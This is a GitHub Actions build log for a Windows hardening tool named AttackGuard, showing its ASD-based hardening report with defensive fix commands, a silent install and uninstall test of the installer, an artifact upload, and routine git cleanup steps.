+2026-12-08T10:39:24.4707200Z   [ASK ] ML3 Backup administrators cannot delete backups during the retention period
+2026-12-08T10:39:24.4707643Z          fix:   Use immutable (WORM / object-lock) backup storage.
+2026-12-08T10:39:24.4707889Z 
+2026-12-08T10:39:24.4708045Z ASD SYSTEM HARDENING (ISM / HARDENING GUIDES)
+2026-12-08T10:39:24.4708361Z   [FAIL]     Built-in Administrator account disabled
+2026-12-08T10:39:24.4708782Z          found: runneradmin: enabled=True
+2026-12-08T10:39:24.4709224Z          fix:   Disable it: net user Administrator /active:no (after making sure another admin account exists).
+2026-12-08T10:39:24.4709665Z   [OK  ]     Guest account disabled
+2026-12-08T10:39:24.4709975Z   [OK  ]     WDigest does not store passwords in memory
+2026-12-08T10:39:24.4710283Z   [OK  ]     Cached domain logons limited (ASD: 1)
+2026-12-08T10:39:24.4710630Z   [WARN]     Only NTLMv2 allowed (refuse LM and NTLM)
+2026-12-08T10:39:24.4710984Z          found: LmCompatibilityLevel=None
+2026-12-08T10:39:24.4711435Z          fix:   Set 'LAN Manager authentication level' to 'Send NTLMv2 response only. Refuse LM & NTLM' (5).
+2026-12-08T10:39:24.4711912Z   [WARN]     Anonymous enumeration of accounts and shares blocked
+2026-12-08T10:39:24.4712277Z          found: RestrictAnonymous=0, RestrictAnonymousSAM=1
+2026-12-08T10:39:24.4712732Z          fix:   Set RestrictAnonymous=1 and RestrictAnonymousSAM=1.   [auto-fix: WIN-ANON]
+2026-12-08T10:39:24.4713194Z   [FAIL]     Antivirus real-time protection on
+2026-12-08T10:39:24.4713712Z          found: Defender real-time: False; other AV: none
+2026-12-08T10:39:24.4714228Z          fix:   Turn on Microsoft Defender real-time protection.
+2026-12-08T10:39:24.4714548Z   [OK  ]     Windows Firewall on for all profiles
+2026-12-08T10:39:24.4714878Z   [OK  ]     SMBv1 disabled
+2026-12-08T10:39:24.4715141Z   [WARN]     SMB signing always required
+2026-12-08T10:39:24.4715419Z          found: server=None, client=None
+2026-12-08T10:39:24.4715821Z          fix:   Require SMB signing (check old NAS devices still work).   [auto-fix: WIN-SMBSIGN]
+2026-12-08T10:39:24.4716362Z   [FAIL]     LLMNR disabled (stops credential-relay attacks)
+2026-12-08T10:39:24.4716790Z          found: EnableMulticast=None
+2026-12-08T10:39:24.4717498Z          fix:   Group Policy: Turn off multicast name resolution.   [auto-fix: WIN-LLMNR]
+2026-12-08T10:39:24.4718051Z   [FAIL]     AutoRun/AutoPlay off for all drives
+2026-12-08T10:39:24.4718485Z          found: NoDriveTypeAutoRun=None, NoAutorun=None
+2026-12-08T10:39:24.4718876Z          fix:   Turn off AutoPlay for all drives.   [auto-fix: WIN-AUTORUN]
+2026-12-08T10:39:24.4719290Z   [OK  ]     Remote Desktop requires Network Level Authentication
+2026-12-08T10:39:24.4719643Z   [WARN]     System drive encrypted with BitLocker
+2026-12-08T10:39:24.4719979Z          found: BitLocker: {'protection': 'Off', 'method': 'None'}
+2026-12-08T10:39:24.4720401Z          fix:   Turn on BitLocker (XTS-AES 256) for the system drive.
+2026-12-08T10:39:24.4720769Z   [WARN]     Secure Boot on
+2026-12-08T10:39:24.4721377Z          found: Secure Boot: False
+2026-12-08T10:39:24.4721683Z          fix:   Enable Secure Boot in UEFI firmware settings.
+2026-12-08T10:39:24.4722040Z   [FAIL]     Minimum password length at least 15 characters (ASD)
+2026-12-08T10:39:24.4722397Z          found: Minimum password length: 0
+2026-12-08T10:39:24.4722886Z          fix:   Set minimum password length to 15+ (passphrases). Use Group Policy for domain accounts.   [auto-fix: WIN-ACCOUNTS]
+2026-12-08T10:39:24.4723416Z   [FAIL]     Account locks after 5 bad passwords
+2026-12-08T10:39:24.4723821Z          found: Lockout threshold: 10
+2026-12-08T10:39:24.4724282Z          fix:   net accounts /lockoutthreshold:5 /lockoutwindow:15   [auto-fix: WIN-ACCOUNTS]
+2026-12-08T10:39:24.4724740Z   [WARN]     Screen locks after 15 minutes of inactivity
+2026-12-08T10:39:24.4725073Z          found: InactivityTimeoutSecs=None
+2026-12-08T10:39:24.4725511Z          fix:   Set 'Interactive logon: Machine inactivity limit' to 900 seconds.   [auto-fix: WIN-SCREENLOCK]
+2026-12-08T10:39:24.4726030Z   [OK  ]     Security auditing on for logons, account changes, privilege use
+2026-12-08T10:39:24.4726448Z   [WARN]     Security event log large enough (>= 1 GB recommended)
+2026-12-08T10:39:24.4726788Z          found: 20 MB
+2026-12-08T10:39:24.4727152Z          fix:   wevtutil sl Security /ms:1073741824   [auto-fix: WIN-LOGSIZE]
+2026-12-08T10:39:24.4727375Z 
+2026-12-08T10:39:24.4727781Z Automatic fixes available: WIN-ACCOUNTS, WIN-ANON, WIN-AUTORUN, WIN-CMDLINE, WIN-LLMNR, WIN-LOGSIZE, WIN-LSAPPL, WIN-PSLOG, WIN-SCREENLOCK, WIN-SMBSIGN
+2026-12-08T10:39:24.4728532Z   Apply:  attackguard harden --fix ID[,ID]   (or --fix safe)      Undo: attackguard harden --undo
+2026-12-08T10:39:24.4728853Z 
+2026-12-08T10:39:24.4729016Z HTML report: D:\a\AttackGuard\AttackGuard\hardening-report.html
+2026-12-08T10:39:24.5908678Z ##[group]Run $setup = (Get-ChildItem dist\AttackGuard-*-setup.exe).FullName
+2026-12-08T10:39:24.5909454Z [36;1m$setup = (Get-ChildItem dist\AttackGuard-*-setup.exe).FullName[0m
+2026-12-08T10:39:24.5910068Z [36;1mStart-Process $setup -ArgumentList "/VERYSILENT /SUPPRESSMSGBOXES /NORESTART /LOG=install.log" -Wait[0m
+2026-12-08T10:39:24.5910553Z [36;1mGet-Service AttackGuard[0m
+2026-12-08T10:39:24.5910934Z [36;1m& "$env:ProgramFiles\AttackGuard\attackguard.exe" --version[0m
+2026-12-08T10:39:24.5911518Z [36;1mStart-Process "$env:ProgramFiles\AttackGuard\unins000.exe" -ArgumentList "/VERYSILENT /SUPPRESSMSGBOXES" -Wait[0m
+2026-12-08T10:39:24.5912055Z [36;1mStart-Sleep 5[0m
+2026-12-08T10:39:24.5912698Z [36;1mif (Get-Service AttackGuard -ErrorAction SilentlyContinue) { throw "service still installed" }[0m
+2026-12-08T10:39:24.5972420Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T10:39:24.5972786Z env:
+2026-12-08T10:39:24.5973255Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:24.5973688Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T10:39:24.5974138Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:24.5974539Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:24.5975490Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:24.5975838Z ##[endgroup]
+2026-12-08T10:39:35.9555505Z 
+2026-12-08T10:39:35.9563556Z [32;1mStatus  [0m[32;1m Name              [0m[32;1m DisplayName[0m
+2026-12-08T10:39:35.9565229Z [32;1m------  [0m [32;1m----              [0m [32;1m-----------[0m
+2026-12-08T10:39:35.9565817Z Running  AttackGuard        AttackGuard
+2026-12-08T10:39:36.0589108Z 0.2.0
+2026-12-08T10:39:44.4525554Z 
+2026-12-08T10:39:44.4939611Z ##[group]Run actions/upload-artifact@v4
+2026-12-08T10:39:44.4940066Z with:
+2026-12-08T10:39:44.4940321Z   name: windows
+2026-12-08T10:39:44.4940543Z   path: dist/*-setup.exe
+2026-12-08T10:39:44.4940827Z   if-no-files-found: warn
+2026-12-08T10:39:44.4941080Z   compression-level: 6
+2026-12-08T10:39:44.4941298Z   overwrite: false
+2026-12-08T10:39:44.4941533Z   include-hidden-files: false
+2026-12-08T10:39:44.4941764Z env:
+2026-12-08T10:39:44.4942016Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:44.4942513Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T10:39:44.4942908Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:44.4943289Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:44.4943672Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:44.4943959Z ##[endgroup]
+2026-12-08T10:39:44.6563815Z (node:2824) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+2026-12-08T10:39:44.6564497Z (Use `node --trace-deprecation ...` to show where the warning was created)
+2026-12-08T10:39:44.6618601Z With the provided path, there will be 1 file uploaded
+2026-12-08T10:39:44.6622444Z Artifact name is valid!
+2026-12-08T10:39:44.6624294Z Root directory input is valid!
+2026-12-08T10:39:44.9355670Z Beginning upload of artifact content to blob storage
+2026-12-08T10:39:45.1744299Z (node:2824) [DEP0169] DeprecationWarning: `url.parse()` behavior is not standardized and prone to errors that have security implications. Use the WHATWG URL API instead. CVEs are not issued for `url.parse()` vulnerabilities.
+2026-12-08T10:39:45.8998785Z Uploaded bytes 8388608
+2026-12-08T10:39:46.1322254Z Uploaded bytes 14768925
+2026-12-08T10:39:46.1778051Z Finished uploading artifact content to blob storage!
+2026-12-08T10:39:46.1779159Z SHA256 digest of uploaded artifact zip is 37eec98292c1ae63e4785f4d29feae42d1659ffa9262e606e6bbfa59d8ec6f93
+2026-12-08T10:39:46.1780220Z Finalizing artifact upload
+2026-12-08T10:39:46.5340448Z Artifact windows.zip successfully finalized. Artifact ID 16157893361
+2026-12-08T10:39:46.5341392Z Artifact windows has been successfully uploaded! Final size is 14768925 bytes. Artifact ID is 16157893361
+2026-12-08T10:39:46.5351880Z Artifact download URL: https://github.com/hksit/AttackGuard/actions/runs/48041721564/artifacts/16157893361
+2026-12-08T10:39:46.5710485Z Post job cleanup.
+2026-12-08T10:39:46.6907917Z (node:8972) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+2026-12-08T10:39:46.6908571Z (Use `node --trace-deprecation ...` to show where the warning was created)
+2026-12-08T10:39:46.7202058Z Post job cleanup.
+2026-12-08T10:39:46.8713332Z [command]"C:\Program Files\Git\bin\git.exe" version
+2026-12-08T10:39:46.9011782Z git version 2.56.1.windows.1
+2026-12-08T10:39:46.9075982Z Temporarily overriding HOME='D:\a\_temp\1c5a6fad-febc-4bbf-8778-9cde56a8af51' before making global git config changes
+2026-12-08T10:39:46.9077177Z Adding repository directory to the temporary git global config as a safe directory
+2026-12-08T10:39:46.9086047Z [command]"C:\Program Files\Git\bin\git.exe" config --global --add safe.directory D:\a\AttackGuard\AttackGuard
+2026-12-08T10:39:46.9418769Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp core\.sshCommand
+2026-12-08T10:39:46.9729987Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :\""
+2026-12-08T10:39:47.4576960Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+2026-12-08T10:39:47.4839599Z http.https://github.com/.extraheader
+2026-12-08T10:39:47.4881236Z [command]"C:\Program Files\Git\bin\git.exe" config --local --unset-all http.https://github.com/.extraheader
+2026-12-08T10:39:47.5183355Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :\""
+2026-12-08T10:39:47.9997133Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp ^includeIf\.gitdir:
+2026-12-08T10:39:48.0301826Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "git config --local --show-origin --name-only --get-regexp remote.origin.url"
+2026-12-08T10:39:48.5178129Z Cleaning up orphan processes
+2026-12-08T10:39:48.5880718Z ##[warning]Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/setup-python@v5, actions/upload-artifact@v4. For more information see: https://github.blog/changelog/2025-09-19-deprecation-of-node-20-on-github-actions-runners/
